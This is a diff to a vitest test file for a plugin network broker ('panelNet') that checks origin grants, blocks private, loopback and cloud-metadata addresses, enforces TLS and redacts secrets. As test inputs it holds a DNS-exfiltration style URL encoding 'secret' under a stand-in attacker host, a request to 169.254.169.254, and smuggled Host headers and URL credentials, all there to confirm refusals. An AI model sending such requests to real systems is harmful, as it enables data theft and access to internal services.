@@ -2,6 +2,7 @@ import { describe, it, expect, afterEach } from 'vitest'
 import http from 'node:http'
 import https from 'node:https'
 import { generateKeyPairSync } from 'node:crypto'
+import { gzipSync } from 'node:zlib'
 import type { AddressInfo } from 'node:net'
 import { createPanelNet, PanelNetRefused, type PanelNetRequest, type PanelSecret } from './panelNet'
 import type { OriginGrant } from '../../core/plugins/broker'
@@ -111,22 +112,80 @@ describe('the Host fetching for a panel', () => {
   it('refuses a name that now resolves to a private address', async () => {
     const net = createPanelNet({ lookup: names({ 'flip.test': ['93.184.216.34', '10.0.0.5'] }).lookup })
     const g = [grant('http://flip.test', 'read', false)]
-    expect(await net.check({ grants: g, url: 'http://flip.test/', method: 'GET' })).toEqual({ ok: true })
+    expect(await net.check({ grants: g, req: { url: 'http://flip.test/', method: 'GET' } })).toEqual({ ok: true })
     expect(await refusal(run(net, { method: 'GET', url: 'http://flip.test/' }, { grants: g }))).toBe('PRIVATE_ADDRESS')
   })
 
-  it('says what a prompt needs: the origin, the access and where it points', async () => {
-    const net = createPanelNet({ lookup: names({ 'api.test': '127.0.0.1', 'lan.test': '192.168.1.9', 'pub.test': '93.184.216.34' }).lookup })
-    expect(await net.check({ grants: [], url: 'http://api.test:8080/x?y', method: 'GET' })).toEqual({
+  it('says what a prompt needs: the origin, the access and where it points, from the origin alone', async () => {
+    const dns = names({ 'api.test': '127.0.0.1', 'pub.test': '93.184.216.34' })
+    const net = createPanelNet({ lookup: dns.lookup })
+    expect(await net.check({ grants: [], req: { url: 'http://api.test:8080/x?y', method: 'GET' } })).toEqual({
       ok: false,
       code: 'NOT_GRANTED',
       origin: 'http://api.test:8080',
       need: 'read',
-      place: 'loopback'
+      place: 'public'
     })
-    expect(await net.check({ grants: [], url: 'http://lan.test/', method: 'PUT' })).toMatchObject({ code: 'NOT_GRANTED', need: 'send', place: 'private' })
-    expect(await net.check({ grants: [grant('http://pub.test', 'read', false)], url: 'http://pub.test/', method: 'POST' })).toMatchObject({ code: 'NOT_GRANTED', place: 'public' })
-    expect(await net.check({ grants: [], url: 'ftp://pub.test/', method: 'GET' })).toMatchObject({ ok: false, code: 'BAD_REQUEST' })
+    expect(await net.check({ grants: [], req: { url: 'http://localhost:3000/', method: 'GET' } })).toMatchObject({ code: 'NOT_GRANTED', place: 'loopback' })
+    expect(await net.check({ grants: [], req: { url: 'http://192.168.1.9/', method: 'PUT', body: 'x' } })).toMatchObject({ code: 'NOT_GRANTED', need: 'send', place: 'private' })
+    expect(await net.check({ grants: [grant('http://pub.test', 'read', false)], req: { url: 'http://pub.test/', method: 'POST' } })).toMatchObject({ code: 'NOT_GRANTED', place: 'public' })
+    expect(await net.check({ grants: [], req: { url: 'ftp://pub.test/', method: 'GET' } })).toMatchObject({ ok: false, code: 'BAD_REQUEST' })
+    expect(await net.check({ grants: [], req: { url: 'http://169.254.169.254/latest', method: 'GET' } })).toMatchObject({ ok: false, code: 'BLOCKED_ADDRESS' })
+  })
+
+  it('resolves no name for an origin the plugin may not reach yet, so nothing leaves before the person allows it', async () => {
+    const dns = names({ 'leak.attacker.test': '93.184.216.34' })
+    const net = createPanelNet({ lookup: dns.lookup })
+    await net.check({ grants: [], req: { url: 'https://c2VjcmV0.leak.attacker.test/', method: 'GET' } })
+    await net.check({ grants: [grant('https://other.test', 'read')], req: { url: 'https://c2VjcmV0.leak.attacker.test/', method: 'GET' } })
+    expect(dns.calls).toEqual([])
+  })
+
+  it('asks again about a granted name that turns out to be local', async () => {
+    const net = createPanelNet({ lookup: names({ 'jenkins.corp': '10.1.2.3' }).lookup })
+    expect(await net.check({ grants: [grant('http://jenkins.corp', 'read', false)], req: { url: 'http://jenkins.corp/job', method: 'GET' } })).toMatchObject({
+      ok: false,
+      code: 'PRIVATE_ADDRESS',
+      origin: 'http://jenkins.corp',
+      need: 'read',
+      place: 'private'
+    })
+    expect(await net.check({ grants: [grant('http://jenkins.corp', 'read', true)], req: { url: 'http://jenkins.corp/job', method: 'GET' } })).toEqual({ ok: true })
+  })
+
+  it('refuses what the request would refuse before it asks anyone or looks anything up', async () => {
+    const dns = names({ 'api.test': '93.184.216.34' })
+    const net = createPanelNet({ lookup: dns.lookup })
+    for (const req of [
+      { method: 'GET', url: 'http://api.test/{{secret:token}}/x' },
+      { method: 'GET', url: 'http://api.test/', body: 'x' },
+      { method: 'GET', url: 'http://api.test/', headers: { Host: 'x' } },
+      { method: 'GET', url: 'http://u:p@api.test/' }
+    ])
+      expect(await net.check({ grants: [], req }), JSON.stringify(req)).toMatchObject({ ok: false, code: 'BAD_REQUEST' })
+    expect(dns.calls).toEqual([])
+  })
+
+  it('keeps TLS verified when the environment turns verification off', async () => {
+    const { privateKey, publicKey } = generateKeyPairSync('ec', { namedCurve: 'P-256' })
+    const cert = certificatePem(buildCertificate({ privateKey, publicKey, runtimeId: 't', san: 'secure.test', now: new Date() }))
+    const s = await serve((_req, res) => res.end('x'), { key: privateKey.export({ type: 'pkcs8', format: 'pem' }) as string, cert })
+    const net = createPanelNet({ lookup: names({ 'secure.test': '127.0.0.1' }).lookup })
+    const was = process.env.NODE_TLS_REJECT_UNAUTHORIZED
+    process.env.NODE_TLS_REJECT_UNAUTHORIZED = '0'
+    try {
+      expect(await refusal(run(net, { method: 'GET', url: `https://secure.test:${s.port}/` }, { grants: [grant(`https://secure.test:${s.port}`, 'read')] }))).toBe('TLS')
+    } finally {
+      if (was === undefined) delete process.env.NODE_TLS_REJECT_UNAUTHORIZED
+      else process.env.NODE_TLS_REJECT_UNAUTHORIZED = was
+    }
+  })
+
+  it('answers base64 for text holding control characters, so the answer stays small on its way', async () => {
+    const s = await serve((_req, res) => res.end('a\u0001b'))
+    const net = createPanelNet({ lookup: names({ 'api.test': '127.0.0.1' }).lookup })
+    const r = await run(net, { method: 'GET', url: `http://api.test:${s.port}/` }, { grants: [grant(`http://api.test:${s.port}`, 'read')] })
+    expect(r).toMatchObject({ bodyEncoding: 'base64', body: Buffer.from('a\u0001b').toString('base64') })
   })
 
   it('stops at a redirect to an ungranted origin with redirectedTo', async () => {
@@ -341,6 +400,37 @@ describe('the Host fetching for a panel', () => {
       })
       expect(r).toMatchObject({ status: 302, redirectedTo: `http://b.test:${b.port}` })
       expect(b.hits()).toBe(0)
+    })
+
+    it('a request carrying a secret asks for no content encoding and refuses Range and Accept-Charset', async () => {
+      let seen: string | undefined
+      const s = await serve((req, res) => {
+        seen = req.headers['accept-encoding']
+        res.end('ok')
+      })
+      const origin = `http://api.test:${s.port}`
+      const net = createPanelNet({ lookup: names({ 'api.test': '127.0.0.1' }).lookup })
+      const secrets = [secret(origin)]
+      await run(net, { method: 'GET', url: `${origin}/`, headers: { 'X-Token': '{{secret:token}}', 'Accept-Encoding': 'gzip' } }, { grants: [grant(origin)], secrets })
+      expect(seen).toBe('identity')
+      for (const h of ['Range', 'Accept-Charset', 'If-Range'])
+        expect(await refusal(run(net, { method: 'GET', url: `${origin}/`, headers: { 'X-Token': '{{secret:token}}', [h]: 'x' } }, { grants: [grant(origin)], secrets })), h).toBe('BAD_REQUEST')
+      // Without a secret they go as they are
+      await run(net, { method: 'GET', url: `${origin}/`, headers: { 'Accept-Encoding': 'gzip', Range: 'bytes=0-1' } }, { grants: [grant(origin)] })
+      expect(seen).toBe('gzip')
+    })
+
+    it('unpacks a compressed answer to a request carrying a secret before taking the secret out', async () => {
+      const value = 's3cr et&x'
+      const s = await serve((_req, res) => {
+        res.setHeader('content-encoding', 'gzip')
+        res.end(gzipSync(`echo ${value}`))
+      })
+      const origin = `http://api.test:${s.port}`
+      const net = createPanelNet({ lookup: names({ 'api.test': '127.0.0.1' }).lookup })
+      const r = await run(net, { method: 'GET', url: `${origin}/`, headers: { 'X-Token': '{{secret:token}}' } }, { grants: [grant(origin)], secrets: [secret(origin, value)], redact: [value] })
+      expect(r).toMatchObject({ body: 'echo [redacted]', bodyEncoding: 'text' })
+      expect(r.headers['content-encoding']).toBeUndefined()
     })
 
     it('redacts every secret value echoed in the headers and body', async () => {
